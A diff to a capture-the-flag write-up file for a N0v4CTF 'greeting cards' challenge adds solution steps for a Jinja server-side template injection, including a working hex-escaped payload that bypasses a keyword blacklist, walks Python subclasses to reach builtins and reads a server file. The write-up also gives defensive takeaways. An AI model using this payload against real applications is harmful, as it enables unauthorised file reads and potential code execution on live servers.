@@ -27,5 +27,13 @@ heading = "Result"
 text = "The generated card displayed the challenge flag and the N0v4CTF checker awarded 100 points. The result demonstrated that keyword filtering did not remove the underlying server-side template injection boundary."
 
 [[sections]]
+heading = "Solution steps"
+text = "1. Send POST /preview with name and message. The message {{7*7}} renders as 49, confirming Jinja evaluation. The expression {{config}} returns Forbidden keyword detected!\n\n2. Jinja decodes hexadecimal escapes such as \\x5f in string literals after the blacklist checks the raw input. Use this to hide attribute names while keeping the same names at template evaluation time.\n\n3. Traverse dict.__class__.__mro__[1].__subclasses__(), select warnings.catch_warnings, access builtins, and call open on /sec_d52e01d6.txt. The observed payload was: {% for c in dict[\"\\x5f\\x5f\\x63\\x6c\\x61\\x73\\x73\\x5f\\x5f\"][\"\\x5f\\x5f\\x6d\\x72\\x6f\\x5f\\x5f\"][1][\"\\x5f\\x5f\\x73\\x75\\x62\\x63\\x6c\\x61\\x73\\x73\\x65\\x73\\x5f\\x5f\"]() %}{% if c[\"\\x5f\\x5f\\x6e\\x61\\x6d\\x65\\x5f\\x5f\"] == \"\\x63\\x61\\x74\\x63\\x68\\x5f\\x77\\x61\\x72\\x6e\\x69\\x6e\\x67\\x73\" %}{{c()[\"\\x5f\\x6d\\x6f\\x64\\x75\\x6c\\x65\"][\"\\x5f\\x5f\\x62\\x75\\x69\\x6c\\x74\\x69\\x6e\\x73\\x5f\\x5f\"][\"\\x6f\\x70\\x65\\x6e\"](\"\\x2f\\x73\\x65\\x63\\x5f\\x64\\x35\\x32\\x65\\x30\\x31\\x64\\x36\\x2e\\x74\\x78\\x74\")[\"\\x72\\x65\\x61\\x64\"]()}}{% endif %}{% endfor %}\n\n4. The preview returns NVR{ssti_bl4ckl1st_byp4ss_v14_attr}. The checker confirmed Correct! +100 points."
+images = [
+  { src = "assets/writeups/n0v4ctf-2026/greeting-cards-evidence-payload.png", alt = "Greeting card form containing the template injection probe.", caption = "The payload is submitted through the card preview form." },
+  { src = "assets/writeups/n0v4ctf-2026/greeting-cards-evidence-output.png", alt = "Rendered greeting card showing the challenge flag.", caption = "The preview confirms server-side template evaluation." },
+]
+
+[[sections]]
 heading = "Defensive takeaways"
 text = "Render a fixed Jinja template and pass the name and message as data. Escape HTML output, keep the template context narrow, and ensure the renderer cannot read unnecessary files or credentials."
